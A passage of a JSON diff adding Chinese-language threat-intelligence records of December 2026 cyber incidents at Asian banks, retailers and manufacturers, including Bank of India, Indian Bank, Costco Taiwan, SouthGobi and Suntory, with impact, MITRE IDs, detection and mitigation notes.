@@ -1,0 +1,2059 @@
+{
+  "incidents": [
+    {
+      "incident_id": "INC-20261224-BOI-UA-IN",
+      "title": "印度银行（Bank of India）本土通用应用交易流疑遭网络入侵，紧急暂停转账与二维码支付",
+      "victim": "Bank of India（印度银行本土数字银行平台）",
+      "industry": "国有商业银行与零售对公金融",
+      "industry_category": "FINANCE_CRYPTO",
+      "region": "南亚（印度）",
+      "country_codes": [
+        "IN"
+      ],
+      "region_group": "APAC",
+      "incident_type": "CLOUD_IDENTITY",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "INVESTIGATING",
+      "is_active_threat": true,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "BSE/NSE 交易所监管披露暂未提及 AI 攻击工具使用线索。",
+      "loss_level": "MINOR",
+      "loss_estimate": "Bank of India 披露事件对其本土业务运营、财务表现及业务连续性暂未造成重大影响，但零售及企业网银转账与二维码支付预防性暂停",
+      "attack_method": "CREDENTIAL_ABUSE",
+      "attack_vector": "攻击者疑似在印度银行通用应用（Universal Application，UA）交易流中发起未遂网络入侵并导致少数客户登录凭据面临泄露风险。",
+      "related_cves": [],
+      "mitre_ttps": "T1078, T1190",
+      "impact_scope": "1. 印度银行（Bank of India）零售网银（Omni Retail）、企业网银（Omni Biz）及手机银行资金转账与新增收款人功能临时暂停；\n2. 移动银行应用 Omni Neo 仅保留账户查看功能，全部交易操作及二维码支付服务暂时停用；\n3. 少数客户登录凭据疑遭泄露，尚未披露具体受影响客户数或资损金额（此前 12 月 19–21 日该行肯尼亚及乌干达分支亦曾遇同类未授权访问尝试，见 INC-20261222-A3F8DF）。",
+      "iocs": "1. 截至交易所公告暂未公开攻击源 IP 或具体恶意指标（待披露）。",
+      "detection_and_hunting": "1. 审计 Universal Application（UA）交易流与网银认证网关的异常会话创建及凭据撞库/盗用日志；\n2. 排查疑似受影响客户账户近期的异常登录、收款人变更与设备绑定记录。",
+      "summary": "2026 年 12 月 24 日，印度国有大型商业银行 Bank of India（BOI）向印度证券交易所（BSE/NSE）提交监管披露，确认在其本土通用应用（Universal Application，UA）的交易流中检测到一起疑似未遂网络安全事件，怀疑少数客户的登录凭据可能已遭泄露。为防止潜在未授权资金划转，该行立即启动应急预案，暂停零售网银、手机银行及企业网银的资金转账与新增收款人功能，Omni Retail 与 Omni Biz 网银服务暂不可用，Omni Neo 移动应用仅保留只读查询并暂停二维码支付。银行表示正深入开展技术评估与加固，目前对本土运营与财务无重大影响。",
+      "response_actions": "1. 立即暂停零售网银、手机银行及企业网银的转账、新增收款人与二维码支付，并将 Omni Neo 降级为只读查看模式；\n2. 针对疑似凭据受损客户启动保护措施并开展系统性技术排查，依规向 BSE/NSE 提交披露。",
+      "mitigation": "1. 强制疑似凭据暴露账户重置密码与交易 PIN，对新增收款人及大额转账实施强化双因素核验；\n2. 全面审计 Universal Application 交易流接口与会话令牌隔离机制。",
+      "official_url": "https://www.livemint.com/industry/banking/bank-of-india-suspends-fund-transfers-qr-payments-after-cyber-threat-which-services-are-affected-11798128011427.html",
+      "references": [
+        "https://www.livemint.com/industry/banking/bank-of-india-suspends-fund-transfers-qr-payments-after-cyber-threat-which-services-are-affected-11798128011427.html"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "CONTAINED",
+          "title": "Bank of India 向印证交所披露本土 UA 交易流安全事件并暂停转账服务",
+          "detail": "检测到 Universal Application 交易流疑似网络入侵且少数客户凭据疑遭泄露，预防性暂停网银转账、新增收款人、二维码支付及 Omni Neo 交易权限，称对本土运营无重大影响。",
+          "source_url": "https://www.livemint.com/industry/banking/bank-of-india-suspends-fund-transfers-qr-payments-after-cyber-threat-which-services-are-affected-11798128011427.html"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-SBILIFE-IN",
+      "title": "印度 SBI Life 寿险公司披露公网应用遭少数 IP 异常高频请求冲击并封堵排查",
+      "victim": "SBI Life Insurance Company Limited",
+      "industry": "人寿保险与金融服务",
+      "industry_category": "FINANCE_CRYPTO",
+      "region": "南亚（印度）",
+      "country_codes": [
+        "IN"
+      ],
+      "region_group": "APAC",
+      "incident_type": "DDOS_OUTAGE",
+      "threat_actor": "待归因",
+      "severity": "MEDIUM",
+      "status": "INVESTIGATING",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "BSE/NSE 监管披露暂未提及 AI 工具使用线索。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "公司披露全部业务运营及客户服务均正常运转且未受影响，具体调查成本与损失暂未披露",
+      "attack_method": "DDOS_FLOOD",
+      "attack_vector": "攻击者从少数特定 IP 地址向 SBI Life 的一款面向互联网应用程序发起异常高并发请求冲击。",
+      "related_cves": [],
+      "mitre_ttps": "T1498, T1190",
+      "impact_scope": "1. SBI Life 面向互联网的某一应用程序遭遇异常高频请求访问；\n2. 封禁涉事 IP 后应用流量恢复正常，核心 IT 环境、网络与系统未见其他异常，业务与客户服务未中断。",
+      "iocs": "1. 监管公告提及涉事少数异常来源 IP 已被立即封禁，具体 IP 列表暂未公开（待披露）。",
+      "detection_and_hunting": "1. 配合事件响应常驻合作伙伴（IRR）深入分析受冲击公网应用访问日志与请求载荷特征；\n2. 核查边缘 WAF 与限流规则对突发高频探测/自动化脚本流量的拦截效果。",
+      "summary": "2026 年 12 月 24 日，印度大型上市寿险公司 SBI Life Insurance 向 BSE 与 NSE 提交监管披露，称其监测到来自少数 IP 地址的异常高频请求针对公司一款面向互联网的应用程序发起冲击，构成疑似网络安全事件。公司立即封堵相关涉事 IP 地址，应用流量随后恢复正常，且未在整体 IT 环境、网络或核心系统中发现其他可疑活动。SBI Life 已委派既有事件响应常驻合作伙伴（IRR）开展深度根因与影响评估，目前业务及客户服务运行正常。",
+      "response_actions": "1. 第一时间封禁发起异常请求的涉事 IP 地址，使公网应用流量迅速恢复正常；\n2. 启用事件响应常驻合作伙伴（IRR）开展深入取证评估，并向交易所履行监管信息披露。",
+      "mitigation": "1. 强化面向公网应用程序的速率限制、人机校验与 WAF 异常流量自动清洗策略；\n2. 持续监控其余外围接口是否存在同类探测或并发请求。",
+      "official_url": "https://dailypioneer.com/technology/sbi-life-flags-suspected-cyber-incident-involving-internet-facing-application",
+      "references": [
+        "https://dailypioneer.com/technology/sbi-life-flags-suspected-cyber-incident-involving-internet-facing-application"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "CONTAINED",
+          "title": "SBI Life 向印证交所披露公网应用遭异常高频请求并封堵涉事 IP",
+          "detail": "检测到少数 IP 对其公网应用发起异常高频请求，已封堵涉事 IP 使流量恢复正常并交由 IRR 团队深入排查，核心业务与客服不受影响。",
+          "source_url": "https://dailypioneer.com/technology/sbi-life-flags-suspected-cyber-incident-involving-internet-facing-application"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-INDIANBANK-IN",
+      "title": "印度银行（Indian Bank）遭海内外僵尸网络恶意流量攻击并预防性关闭网银 4 天，影响 1,200 万用户",
+      "victim": "Indian Bank",
+      "industry": "国有商业银行与零售对公金融",
+      "industry_category": "FINANCE_CRYPTO",
+      "region": "南亚（印度）",
+      "country_codes": [
+        "IN"
+      ],
+      "region_group": "APAC",
+      "incident_type": "DDOS_OUTAGE",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "RESOLVED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "银行官方声明暂未确认攻击流量是否由 AI 代理驱动。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "无客户资金损失或数据泄露，但个人及企业网银预防性停服约 4 天并波及超 1,200 万网银用户",
+      "attack_method": "DDOS_FLOOD",
+      "attack_vector": "攻击者利用来自印度本土及海外多个 IP 地址的僵尸网络发起自动化恶意流量请求冲击 Indian Bank 网上银行平台。",
+      "related_cves": [],
+      "mitre_ttps": "T1498, T1499",
+      "impact_scope": "1. Indian Bank 网上银行自 12 月 20 日起预防性下线约 4 天，影响逾 1,200 万（1.2 crore）零售与对公网银客户；\n2. 期间旗下 IndSMART 移动银行（约 2,800 万用户）、UPI 及 ATM 渠道均维持正常运作；\n3. 银行确认无任何客户资金损失或数据泄露，全部网银服务已于 12 月 23 日凌晨全面恢复。",
+      "iocs": "1. 银行声明提及恶意流量源自印度境内与境外多个僵尸网络 IP 地址，具体 IP 列表未公开（待披露）。",
+      "detection_and_hunting": "1. 复核网银前端边界防火墙与抗 DDoS/Bot 管理策略对跨境分布式僵尸流量的清洗效果；\n2. 审计停服前后的网银认证日志，确认是否存在混杂在恶意流量中的低频凭据探测尝试。",
+      "summary": "2026 年 12 月 23 日，印度国有商业银行 Indian Bank 发布声明宣布在历时约 4 天的预防性下线排查后全面恢复网上银行服务，此次中断影响了逾 1,200 万名个人与对公网银用户。银行透露，自 12 月 20 日起监测到来自国内外多个 IP 地址的僵尸网络对网银平台发起海量恶意流量攻击；为严防渗透与金融欺诈，银行果断暂停网银开展深度安全扫描并升级防火墙及安全系统。停服期间，拥有约 2,800 万用户的 IndSMART 移动银行、UPI 及 ATM 服务均未受影响，亦未发生任何客户数据泄露或资金损失。",
+      "response_actions": "1. 自 12 月 20 日起预防性停用网银应用以开展全量安全扫描，升级核心数字安全层与网络防火墙；\n2. 于 12 月 23 日凌晨全面恢复网上银行服务运行。",
+      "mitigation": "1. 强化面向公网网银门户的抗僵尸网络（Anti-Bot）与分布式清洗防护能力；\n2. 保持网银与移动银行 IndSMART、UPI 通道之间的基础设施与故障域隔离。",
+      "official_url": "https://www.newindianexpress.com/business/2026/Dec/24/indian-bank-restores-net-banking-after-4-day-outage",
+      "references": [
+        "https://www.newindianexpress.com/business/2026/Dec/24/indian-bank-restores-net-banking-after-4-day-outage",
+        "https://bfsi.eletsonline.com/indian-bank-restores-internet-banking/"
+      ],
+      "incident_date": "2026-12-20",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "RESOLVED",
+          "title": "Indian Bank 完成安全扫描与防火墙升级，全面恢复网上银行服务",
+          "detail": "在历时约 4 天预防性下线并加固安全体系后于 12 月 23 日凌晨恢复网银，确认无客户资金或数据损失，IndSMART、UPI 与 ATM 全程正常。",
+          "source_url": "https://www.newindianexpress.com/business/2026/Dec/24/indian-bank-restores-net-banking-after-4-day-outage"
+        },
+        {
+          "event_date": "2026-12-20",
+          "event_type": "CONTAINED",
+          "title": "遭遇海内外僵尸网络恶意流量攻击并预防性关闭网上银行",
+          "detail": "监测到来自海内外多 IP 的海量恶意请求冲击网银平台，随即停用网银应用以防范渗透，波及逾 1,200 万网银用户。",
+          "source_url": "https://www.newindianexpress.com/business/2026/Dec/24/indian-bank-restores-net-banking-after-4-day-outage"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-RUIHSING-TW",
+      "title": "台湾瑞兴银行数字开户平台疑遭黑客异常开户且网银程序异常，紧急关闭三大数字服务",
+      "victim": "瑞兴商业银行股份有限公司（Rui Hsing Commercial Bank / 5863）",
+      "industry": "商业银行与零售金融",
+      "industry_category": "FINANCE_CRYPTO",
+      "region": "亚太（台湾）",
+      "region_group": "APAC",
+      "country_codes": [
+        "TW"
+      ],
+      "incident_type": "OTHER",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "ONGOING",
+      "is_active_threat": true,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "银行重讯与金管会通报暂未提及 AI 手段使用。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "数字开户、个人网银及行动网银 App 三大服务下线排查，恢复时间未定；初查尚未发现客户权益受损或个资外泄",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "2026 年 12 月 24 日凌晨 3 时许，瑞兴银行数字开户平台疑似遭黑客利用异常程序开立数字账户，后续调查又发现网上银行程序存在异常，具体入侵路径正由第三方资安团队鉴识。",
+      "mitre_ttps": "T1190, T1078",
+      "impact_scope": "1. 数字开户平台、网络银行及行动网络银行 App 共三项数字金融服务全面紧急关闭；\n2. 异常开立账户数量与服务恢复时间尚待公布；银行评估暂未见客户资金损失与个资外泄。",
+      "iocs": "1. 银行重讯暂未公布异常操作源 IP 或技术指标（待披露）。",
+      "detection_and_hunting": "1. 全面审计数字开户流程 API 鉴权及凌晨时段异常非正常开户会话日志；\n2. 核查网上银行后台程序完整性校验与未授权文件变更。",
+      "summary": "台湾兴柜银行瑞兴银行（5863）于 2026 年 12 月 24 日下午 17:06 发布重大讯息，披露当日凌晨 3 时其数字开户平台疑似遭黑客异常开户，并在营业后调查中进一步发现网银程序异常。银行当即全面关闭数字开户平台、网络银行及行动网银 App 三大数字服务，并委请第三方资安公司调查；台湾金管会银行局已证实接获重大偶发事件通报，要求 7 个营业日内报送详尽调查报告。",
+      "response_actions": "1. 即时关闭数字开户平台、网络银行及行动网络银行 App 三大服务并启动保全程序；\n2. 委请第三方资安技术公司与专家介入鉴识，并向台湾金管会银行局申报重大偶发事件。",
+      "mitigation": "1. 对所有近期非正常时段开立的数字账户实施只收不付冻结与人工复核；\n2. 完成外部安全鉴识与程序完整性清查前严禁恢复网银及数字开户入口。",
+      "official_url": "https://finance.ettoday.net/news/3294362",
+      "references": [
+        "https://finance.ettoday.net/news/3294362"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "DISCLOSED",
+          "title": "瑞兴银行发布重讯并通报金管会，因数字开户及网银程序异常关闭三大数字服务",
+          "detail": "12 月 24 日凌晨 3 时数字开户平台疑遭黑客异常开户，盘中排查发现网银程序异常后紧急停服并委请第三方鉴识。",
+          "source_url": "https://finance.ettoday.net/news/3294362"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-COSTCO-TW",
+      "title": "台湾好市多（Costco Taiwan）遭盗用会员账号存取系统，870 笔会员含身份证号个资外泄",
+      "victim": "台湾好市多（Costco Taiwan）",
+      "industry": "大型会员制仓储零售",
+      "industry_category": "RETAIL_COMMERCE",
+      "region": "亚太（台湾）",
+      "region_group": "APAC",
+      "country_codes": [
+        "TW"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "官方声明未见 AI 攻击工具使用信息。",
+      "loss_level": "MINOR",
+      "loss_estimate": "确认 870 笔会员资料遭未授权存取，其中 511 笔含姓名、电邮、电话、住址及身份证字号；不含密码与完整信用卡资料",
+      "attack_method": "CREDENTIAL_ABUSE",
+      "attack_vector": "外部攻击者盗用会员账号对台湾好市多系统实施异常访问，经排查系部分账户凭据被盗或撞库所致。",
+      "mitre_ttps": "T1078, T1110.004, T1530",
+      "impact_scope": "1. 共计 870 笔会员记录遭未授权存取，其中 511 笔涉及姓名、电子邮箱、电话、地址及身份证字号，另 359 笔仅涉及会员卡号；\n2. 未涉及会员登录密码及完整信用卡资料。",
+      "iocs": "1. 官方已封锁可疑异常访问账号，暂未公开攻击源 IP（待披露）。",
+      "detection_and_hunting": "1. 审计会员账户异地高频登录及身份证号等敏感档案读取异常规则；\n2. 加强线上系统撞库防护与强制双因素验证（2FA）。",
+      "summary": "2026 年 12 月 24 日，台湾好市多（Costco Taiwan）主动发布声明证实，近期资安团队侦测到外部攻击者盗用会员账号异常存取系统，经清查共 870 笔会员资料遭未授权存取（含 511 笔姓名、身份证号、地址、电话及邮箱，以及 359 笔会员卡号），未涉及密码及完整信用卡信息。公司已封锁可疑账号、修复程序、向主管机关申报并通知受影响会员。",
+      "response_actions": "1. 立即封锁所有可疑与异常存取账号，完成相关程序修复及全天候高强度监控升级；\n2. 依据个资法向主管机关申报，并通过电邮与短信主动通知受影响会员。",
+      "mitigation": "1. 建议会员立即更新密码并启用双因素验证（2FA）；\n2. 提醒警惕冒充好市多名义要求提供密码或付款信息的诈骗电话与钓鱼简讯。",
+      "official_url": "https://money.udn.com/money/story/5612/9960844",
+      "references": [
+        "https://money.udn.com/money/story/5612/9960844"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "DISCLOSED",
+          "title": "台湾好市多证实 870 笔会员资料遭盗号异常存取并完成监管通报",
+          "detail": "511 笔含身份证号及住址、359 笔仅会员卡号，未涉密码与信用卡；已封锁可疑账号并通知会员。",
+          "source_url": "https://money.udn.com/money/story/5612/9960844"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-YANGCHIN-TW",
+      "title": "台湾餐饮上市企业扬秦国际（2755）系统遭不明第三方入侵，部分会员资料遭未授权存取",
+      "victim": "扬秦国际企业股份有限公司（Yang Chin International / 2755，旗下含麦味登等餐饮品牌）",
+      "industry": "连锁餐饮与食品零售",
+      "industry_category": "RETAIL_COMMERCE",
+      "region": "亚太（台湾）",
+      "region_group": "APAC",
+      "country_codes": [
+        "TW"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "MEDIUM",
+      "status": "INVESTIGATING",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "重讯公告未见 AI 攻击工具信息。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "受影响会员人数与具体资料范围尚在清查；官方称不涉及姓名、身份证号与信用卡号，对财务及业务无重大影响",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "扬秦国际信息系统近期检测到不明第三方未授权入侵，导致部分跨餐饮品牌会员资料遭未授权存取，具体渗透路径正委请专业机构鉴识。",
+      "mitre_ttps": "T1190, T1530",
+      "impact_scope": "1. 旗下 App 整合之多个餐饮品牌部分会员资料遭未授权存取，受影响人数清查中；\n2. 确认不涉及会员姓名、身份证字号及信用卡号等高敏信息。",
+      "iocs": "1. 官方重讯暂未公布入侵 IP 或技术 IOC（待披露）。",
+      "detection_and_hunting": "1. 审计多品牌统一会员 App 后端数据库接口及第三方认证通道日志；\n2. 监测针对麦味登等品牌会员的储值或优惠券冒名诈骗。",
+      "summary": "台湾连锁餐饮上市企业扬秦国际（2755，麦味登母公司）于 2026 年 12 月 23 日傍晚 17:00 在公开资讯观测站发布重大讯息（iThome 与资安人科技网 24 日报道），披露系统近期侦测到不明第三方入侵，造成部分会员资料遭未授权存取，但不含姓名、身份证号及信用卡号。公司已采取防护举措、通报主管机关并通过官网、App 及推播提醒会员防骗，后续将委托专业机构资安鉴识。",
+      "response_actions": "1. 立即启动资安应变作业及系统必要防护隔离举措，依法向主管机关通报；\n2. 通过网站、App 及推播通知提醒会员留意诈骗风险，并规划委托外部机构进行资安鉴识。",
+      "mitigation": "1. 提醒 App 会员警惕冒用餐饮品牌名义的订单退款或异常中奖钓鱼简讯；\n2. 对跨品牌会员数据库查询接口实施更严格的访问控制与异常导出告警。",
+      "official_url": "https://www.chinatimes.com/realtimenews/20261224001232-260410",
+      "references": [
+        "https://www.chinatimes.com/realtimenews/20261224001232-260410"
+      ],
+      "incident_date": "2026-12-23",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "DISCLOSED",
+          "title": "扬秦国际发布重讯披露会员系统遭不明第三方入侵并通报主管机关",
+          "detail": "确认不含姓名、身份证号与信用卡号，受影响会员人数清查中，将委外鉴识。",
+          "source_url": "https://www.ithome.com.tw/news/181634"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-SOUTHGOBI-HK",
+      "title": "港股上市矿企南戈壁资源（01878.HK）遭勒索软件攻击，香港与乌兰巴托 IT 系统加密并涉泄密",
+      "victim": "南戈壁资源有限公司（SouthGobi Resources Ltd. / HK:1878 / TSX-V:SGQ）",
+      "industry": "煤炭开采与矿业能源",
+      "industry_category": "ENERGY_UTILITIES",
+      "region": "亚太（中国香港 / 蒙古乌兰巴托分支）",
+      "region_group": "APAC",
+      "country_codes": [
+        "HK"
+      ],
+      "incident_type": "RANSOMWARE",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "INVESTIGATING",
+      "is_active_threat": true,
+      "data_leaked": true,
+      "ransom_demanded": true,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "上市公司公告未见 AI 技术参与信号。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "香港及乌兰巴托服务器内部分生产、财务及行政电子数据遭加密致无法访问，业务运营在恢复期间预计受暂时不利影响；敖包特陶勒盖煤矿采煤及销售正常",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "2026 年 12 月 15 日（香港时间）公司侦测到涉及勒索软件的网络安全事件，波及位于中国香港及蒙古乌兰巴托的部分 IT 系统，机密资料遭未授权存取且部分服务器数据被加密。",
+      "mitre_ttps": "T1486, T1530, T1489",
+      "impact_scope": "1. 香港及蒙古乌兰巴托办公 IT 系统中存储的生产、财务与企业行政数据遭勒索加密且公司私人及机密资料遭未授权访问；\n2. 部分雇员个人资料可能受波及（客户及供应商多为企业法人，一般不含大量个人数据）；\n3. 蒙古敖包特陶勒盖（Ovoot Tolgoi）煤矿现场开采及煤炭销售作业正常维持。",
+      "iocs": "1. 公司公告暂未披露勒索组织名称、勒索信或具体技术 IOC（待披露）。",
+      "detection_and_hunting": "1. 全面审计香港总部与乌兰巴托分部间 VPN/域控跨区认证日志及加密勒索载荷残留；\n2. 核查企业财务及矿产运营机密文件是否在地下论坛流出。",
+      "summary": "香港交易所及多伦多创业板上市矿企南戈壁资源有限公司（01878.HK）于 2026 年 12 月 23 日发布公告，披露于 12 月 15 日侦测到一宗勒索软件网络安全事件，波及位于中国香港及蒙古乌兰巴托的部分 IT 系统，导致部分生产、财务与企业行政数据遭加密，私人及机密数据以及部分员工个人信息面临未授权存取风险。公司已隔离下线受影响系统、聘请外部蒙古网安机构与法律顾问调查恢复，并已向香港执法部门报案；敖包特陶勒盖煤矿生产销售未受阻。",
+      "response_actions": "1. 侦测异常后立即隔离受影响系统并采取部分系统下线措施，启动事件响应预案；\n2. 聘请外部蒙古网络安全公司及法律顾问开展泄露评估与数据恢复，并向香港执法机关报案及准备向港蒙监管机构通报。",
+      "mitigation": "1. 提醒员工警惕冒名钓鱼或资料滥用风险，待核实受影响员工名单后依法通知；\n2. 强化香港与蒙古分支跨地域 IT 管理网段零信任隔离及离线灾备验证。",
+      "official_url": "https://www.newswire.com/newsroom/en/metals-and-mining/southgobi-announces-cybersecurity-incident-1563989",
+      "references": [
+        "https://www.newswire.com/newsroom/en/metals-and-mining/southgobi-announces-cybersecurity-incident-1563989"
+      ],
+      "incident_date": "2026-12-15",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "DISCLOSED",
+          "title": "南戈壁资源（01878.HK）公告香港及乌兰巴托 IT 系统遭勒索加密与未授权存取",
+          "detail": "确认 12 月 15 日侦测事故，生产财务行政数据遭加密且部分雇员个资恐受波及，已向香港警方报案，煤矿开采未中断。",
+          "source_url": "https://www.newswire.com/newsroom/en/metals-and-mining/southgobi-announces-cybersecurity-incident-1563989"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-SUNTORY-JP",
+      "title": "日本三得利出货管理系统遭入侵一度停发酒水，3,000 名司机外泄且逾 13 万员工家属恐波及",
+      "victim": "サントリーホールディングス株式会社 / サントリービバレッジ＆フード株式会社（Suntory Group）",
+      "industry": "酒类饮料制造与物流供应链",
+      "industry_category": "MANUFACTURING",
+      "region": "亚太（日本）",
+      "region_group": "APAC",
+      "country_codes": [
+        "JP"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "CRITICAL",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "官方及物流媒体报道未见 AI 攻击工具使用信息。",
+      "loss_level": "MAJOR",
+      "loss_estimate": "致 12 月 11 日日本国内酒类与清凉饮料出货一度停摆；确认 3,000 名运输司机外泄，另 37 家法人约 13.3 万名员工及家属与 900 名餐饮员工信息恐外泄",
+      "attack_method": "VULN_EXPLOIT",
+      "attack_vector": "2026 年 12 月 10 日三得利集团在包含出货管理系统的服务器检测到外部未授权访问，11 日因系统障碍暂停全国出货并切断外网，17 日特定泄露范围。",
+      "mitre_ttps": "T1190, T1530, T1489",
+      "impact_scope": "1. 确认外泄：三得利物流（Suntory Logistics）委托运输企业的约 3,000 名货运司机姓名、公司名及电话；\n2. 潜在外泄：2021 年 9 月人事库在册日本国内 37 家集团/关联法人员工约 31,000 人及家属约 102,000 人（合计约 13.3 万人）的姓名、住址、电话与生日，以及餐饮子公司 Dynac 约 900 名员工考勤住址信息（含 8 人薪酬入账银行账号）；\n3. 12 月 11 日全国酒类与清凉饮料出货业务停摆一天，12 日起切替替代系统恢复。",
+      "iocs": "1. 官方公告暂未公布入侵路径、源 IP 或技术指标（待披露）。",
+      "detection_and_hunting": "1. 全面审计物流出货管理服务器及历史人事归档库的跨系统访问轨迹；\n2. 排查 Dynac 8 名员工薪酬账户异常变动及对物流司机的定向社工钓鱼。",
+      "summary": "2026 年 12 月 23 日，日本饮料巨头三得利控股与三得利食品（Suntory）正式通报（LOGISTICS TODAY 24 日详报）：12 月 10 日出货管理系统所在服务器遭未授权访问导致 11 日全国酒类及清凉饮料出货一度中断（12 日起启用替代系统恢复）。17 日排查确认：3,000 名合作物流公司司机个人资料确定外泄，另有 37 家国内集团公司约 3.1 万名员工及 10.2 万名家属（合计逾 13.3 万人）以及子公司 Dynac 约 900 名员工（含 8 个工资银行账号）信息面临泄露风险。公司已向日本个保委申报并开展个别通知。",
+      "response_actions": "1. 12 月 10 日切断外部访问并定位入侵路径，11 日构建临时替代出货系统并在确认安全后于 12 日恢复全国发货；\n2. 12 月 23 日向日本个人信息保护委员会提交速报并启动对象个别联系。",
+      "mitigation": "1. 彻底隔离物流调度与人事历史归档数据库，清理不再使用的跨法人员工历史档案；\n2. 对涉事 8 名薪资账户暴露员工提供银行账户监控及防诈骗协助。",
+      "official_url": "https://www.logi-today.com/1036031",
+      "references": [
+        "https://www.logi-today.com/1036031"
+      ],
+      "incident_date": "2026-12-10",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "DISCLOSED",
+          "title": "三得利通报确认 3,000 名物流司机信息外泄及逾 13 万员工家属恐波及",
+          "detail": "向个人信息保护委员会提交速报，确认不含当前未波及之外的滥用报告，正个别通知受影响人员。",
+          "source_url": "https://www.logi-today.com/1036031"
+        },
+        {
+          "event_date": "2026-12-11",
+          "event_type": "CONTAINED",
+          "title": "因出货管理系统遭入侵障碍暂停全国酒水发货并连夜搭建替代系统",
+          "detail": "12 月 10 日检出未授权访问，11 日停发并完成替代系统安全验证后于 12 日恢复出货。",
+          "source_url": "https://www.logi-today.com/1036031"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-TOYOSUISAN-JP",
+      "title": "日本东洋水产委托方服务器遭漏洞入侵，致 QUO Card Pay 礼券码被盗刷且应募者个资外泄",
+      "victim": "东洋水产株式会社（Toyo Suisan Kaisha / 委托运营商株式会社アルファ Alpha）",
+      "industry": "食品制造与快消品营销",
+      "industry_category": "MANUFACTURING",
+      "region": "亚太（日本）",
+      "region_group": "APAC",
+      "country_codes": [
+        "JP"
+      ],
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "官网公告指出系委托方活动系统服务器漏洞被利用，未见 AI 使用信号。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "发生部分中奖者未使用「QUO Card Pay」电子礼券兑换码遭窃取及实际盗刷，且多项活动报名者个资外泄、进行中活动暂停",
+      "attack_method": "VULN_EXPLOIT",
+      "attack_vector": "2026 年 12 月 16 日外部攻击者利用漏洞侵入受托运营东洋水产营销活动的株式会社 Alpha（アルファ）活动系统服务器。",
+      "mitre_ttps": "T1190, T1199, T1530",
+      "impact_scope": "1. 已确认 2026 年 10–11 月举办的「买馄饨即抽」活动部分中奖者未使用「QUO Card Pay」电子礼券 Value Code 遭窃取并被实际盗用；\n2. 活动参与者姓名、电话、住址、邮箱、LINE ID 等个资确认外泄（系统未收集信用卡信息）；\n3. 进行中的部分促销活动网站被迫下线停机排查。",
+      "iocs": "1. 官方尚未公布具体受利用漏洞编号或入侵源 IP（待披露）。",
+      "detection_and_hunting": "1. 审计活动委托方株式会社 Alpha 同服务器集群下其他快消品牌营销活动的接口漏洞及礼券核销流水；\n2. 监测针对活动报名者 LINE 账号与邮箱的冒名中奖诈骗。",
